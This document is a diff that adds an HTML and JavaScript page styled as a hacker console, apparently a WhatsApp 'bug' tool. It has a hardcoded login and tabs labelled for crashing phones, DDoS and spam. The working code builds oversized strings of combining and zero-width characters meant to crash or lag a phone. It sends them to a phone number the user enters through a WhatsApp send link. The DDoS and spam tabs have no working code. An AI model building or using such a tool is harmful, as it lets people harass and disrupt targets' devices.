@@ -1,0 +1,186 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>ALIX LOZ | V11 FIXED</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;900&family=JetBrains+Mono:wght@400&display=swap');
+        
+        * { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+        body { background: #000; color: #0f0; font-family: 'Orbitron', sans-serif; height: 100vh; overflow: hidden; position: relative; width: 100%; }
+
+        /* MATRIX BG */
+        canvas { position: fixed; inset: 0; z-index: 0; opacity: 0.2; }
+        .overlay { position: fixed; inset: 0; background: linear-gradient(0deg, rgba(0,0,0,0.8) 0%, transparent 100%); z-index: 1; pointer-events: none; }
+
+        /* LOGIN GATE */
+        #login-gate { position: fixed; inset: 0; background: #000; display: flex; justify-content: center; align-items: center; z-index: 9999; }
+        .login-box { border: 2px solid #0f0; padding: 30px; text-align: center; width: 85%; max-width: 320px; background: rgba(0,0,0,0.9); box-shadow: 0 0 30px #0f0; }
+        input { width: 100%; padding: 12px; margin-top: 10px; background: #000; border: 1px solid #0f0; color: #0f0; font-family: 'JetBrains Mono'; text-align: center; outline: none; }
+
+        /* MAIN UI */
+        #main-console { display: none; position: relative; z-index: 10; height: 100vh; display: flex; flex-direction: column; padding: 20px; padding-bottom: 80px; }
+        
+        .header { text-align: center; margin-bottom: 20px; }
+        .header h1 { font-size: 1.5rem; text-shadow: 0 0 10px #0f0; letter-spacing: 3px; }
+        .header p { font-size: 8px; color: #fff; font-family: 'JetBrains Mono'; }
+
+        .content-area { flex: 1; overflow-y: auto; }
+        .card { background: rgba(10,10,10,0.9); border: 1px solid #0f0; padding: 20px; border-radius: 5px; box-shadow: 0 0 15px rgba(0,255,0,0.1); margin-bottom: 15px; }
+
+        .selector-box { width: 100%; padding: 15px; border: 1px solid #0f0; background: #000; cursor: pointer; display: flex; justify-content: space-between; align-items: center; font-size: 10px; margin-bottom: 15px; }
+
+        /* FIXED NAVIGATION */
+        .nav-bar { position: fixed; bottom: 0; left: 0; width: 100%; background: #050505; border-top: 2px solid #0f0; display: flex; z-index: 5000; height: 70px; }
+        .nav-item { flex: 1; display: flex; flex-direction: column; align-items: center; justify-content: center; color: #333; font-size: 9px; font-weight: 900; cursor: pointer; transition: 0.3s; }
+        .nav-item.active { color: #0f0; background: rgba(0,255,0,0.1); text-shadow: 0 0 10px #0f0; }
+
+        .btn-strike { width: 100%; padding: 15px; background: #0f0; color: #000; border: none; font-weight: 900; font-family: 'Orbitron'; cursor: pointer; text-transform: uppercase; margin-top: 5px; }
+
+        /* MODAL SELECTOR */
+        #modal-payload { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.95); z-index: 9000; align-items: center; justify-content: center; }
+        .modal-content { width: 90%; border: 1px solid #0f0; background: #000; padding: 20px; }
+        .opt { padding: 15px; border-bottom: 1px solid #111; cursor: pointer; font-size: 11px; }
+        .opt:hover { background: #0f0; color: #000; }
+
+        #alert-box { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.95); z-index: 10000; justify-content: center; align-items: center; }
+        .msg-box { border: 1px solid #f00; padding: 25px; text-align: center; width: 85%; background: #000; box-shadow: 0 0 40px #f00; }
+    </style>
+</head>
+<body>
+    <canvas id="matrix"></canvas>
+    <div class="overlay"></div>
+
+    <div id="login-gate">
+        <div class="login-box">
+            <h2 style="color:#0f0; font-size:16px;">ACCESS V11</h2>
+            <input type="text" id="user" placeholder="COMMANDER">
+            <input type="password" id="pass" placeholder="KEY: 181020">
+            <button class="btn-strike" onclick="checkAuth()">ACTIVATE</button>
+        </div>
+    </div>
+
+    <div id="main-console" style="display:none;">
+        <div class="header">
+            <h1>ALIX LOZ V11</h1>
+            <p>CORE SYSTEM: <span style="color:#0f0">ACTIVE</span></p>
+        </div>
+
+        <div class="content-area">
+            <div id="tab-bug" class="tab-content">
+                <div class="card">
+                    <div class="selector-box" onclick="openModal()">
+                        <span id="currentP">☢️ NUCLEAR_OS_V11</span>
+                        <span>[SELECT]</span>
+                    </div>
+                    <input type="number" id="targetNum" placeholder="PHONE (628...)">
+                    <button class="btn-strike" onclick="execute('BUG')">STRIKE TARGET</button>
+                </div>
+            </div>
+
+            <div id="tab-ddos" class="tab-content" style="display:none;">
+                <div class="card">
+                    <input type="text" id="targetUrl" placeholder="https://target-site.com">
+                    <button class="btn-strike" style="background:red;" onclick="execute('DDOS')">START FLOOD</button>
+                </div>
+            </div>
+
+            <div id="tab-spam" class="tab-content" style="display:none;">
+                <div class="card">
+                    <input type="number" id="spamNum" placeholder="PHONE (628...)">
+                    <textarea id="spamMsg" placeholder="Payload content..." style="width:100%; background:transparent; border:1px solid #0f0; color:#0f0; margin-top:10px; padding:10px; height:80px; font-family:'JetBrains Mono'; outline:none;"></textarea>
+                    <button class="btn-strike" onclick="execute('SPAM')">LAUNCH BOMB</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="nav-bar">
+            <div class="nav-item active" onclick="switchTab('bug', this)">⚔️ ARSENAL</div>
+            <div class="nav-item" onclick="switchTab('ddos', this)">📡 DDOS</div>
+            <div class="nav-item" onclick="switchTab('spam', this)">🚀 SPAM</div>
+        </div>
+    </div>
+
+    <div id="modal-payload" onclick="closeModal()">
+        <div class="modal-content" onclick="event.stopPropagation()">
+            <h3 style="font-size:12px; border-bottom:1px solid #0f0; padding-bottom:5px; margin-bottom:10px;">SELECT WEAPON</h3>
+            <div class="opt" onclick="setPayload('☢️ NUCLEAR_OS_V11')">☢️ NUCLEAR_OS_V11 (HARD)</div>
+            <div class="opt" onclick="setPayload('💀 KERNEL_TERMINATOR')">💀 KERNEL_TERMINATOR (CRASH)</div>
+            <div class="opt" onclick="setPayload('🔥 RAM_EXPLODER')">🔥 RAM_EXPLODER (LAG)</div>
+            <div class="opt" onclick="setPayload('👺 GHOST_VIRUS')">👺 GHOST_VIRUS (STEALTH)</div>
+            <button class="btn-strike" onclick="closeModal()" style="font-size:10px; padding:5px; margin-top:10px;">CANCEL</button>
+        </div>
+    </div>
+
+    <div id="alert-box">
+        <div class="msg-box">
+            <h2 style="color:#f00; font-size:14px;">EXECUTION LOG</h2>
+            <p id="res-msg" style="color:#0f0; margin:15px 0; font-size:10px; font-family:'JetBrains Mono';"></p>
+            <button class="btn-strike" onclick="stopAll()">DISMISS</button>
+        </div>
+    </div>
+
+    <script>
+        // MATRIX ANIMATION
+        const canvas = document.getElementById('matrix');
+        const ctx = canvas.getContext('2d');
+        canvas.width = window.innerWidth; canvas.height = window.innerHeight;
+        const letters = "01010101HACKER";
+        const fontSize = 10;
+        const columns = canvas.width / fontSize;
+        const drops = Array(Math.floor(columns)).fill(1);
+        function draw() {
+            ctx.fillStyle = "rgba(0, 0, 0, 0.05)"; ctx.fillRect(0, 0, canvas.width, canvas.height);
+            ctx.fillStyle = "#0f0"; ctx.font = fontSize + "px arial";
+            drops.forEach((y, i) => {
+                const text = letters[Math.floor(Math.random() * letters.length)];
+                ctx.fillText(text, i * fontSize, y * fontSize);
+                if (y * fontSize > canvas.height && Math.random() > 0.975) drops[i] = 0;
+                drops[i]++;
+            });
+        }
+        setInterval(draw, 40);
+
+        function checkAuth() {
+            if(document.getElementById('user').value === "AbdlaDoz" && document.getElementById('pass').value === "755") {
+                document.getElementById('login-gate').style.display = 'none';
+                document.getElementById('main-console').style.display = 'flex';
+            } else { alert("ACCESS DENIED!"); }
+        }
+
+        function switchTab(id, el) {
+            document.querySelectorAll('.tab-content').forEach(t => t.style.display = 'none');
+            document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
+            document.getElementById('tab-'+id).style.display = 'block';
+            el.classList.add('active');
+        }
+
+        function openModal() { document.getElementById('modal-payload').style.display = 'flex'; }
+        function closeModal() { document.getElementById('modal-payload').style.display = 'none'; }
+        function setPayload(p) { document.getElementById('currentP').innerText = p; closeModal(); }
+
+        const payloads = {
+            '☢️ NUCLEAR_OS_V11': '҉'.repeat(15000),
+            '💀 KERNEL_TERMINATOR': ''.repeat(12000),
+            '🔥 RAM_EXPLODER': 'జ్ఞা'.repeat(8000),
+            '👺 GHOST_VIRUS': '‌'.repeat(30000)
+        };
+
+        function execute(type) {
+            let info = "";
+            if(type === 'BUG') {
+                const n = document.getElementById('targetNum').value;
+                const p = document.getElementById('currentP').innerText;
+                if(!n) return alert("TARGET?");
+                window.open(`https://api.whatsapp.com/send?phone=${n}&text=${encodeURIComponent(payloads[p])}`, '_blank');
+                info = `SENT TO: ${n}<br>WEAPON: ${p}`;
+            }
+            document.getElementById('res-msg').innerHTML = info + "<br><br>BY AL NOT DEV ⚔️";
+            document.getElementById('alert-box').style.display = 'flex';
+        }
+
+        function stopAll() { document.getElementById('alert-box').style.display = 'none'; }
+    </script>
+</body>
+</html>
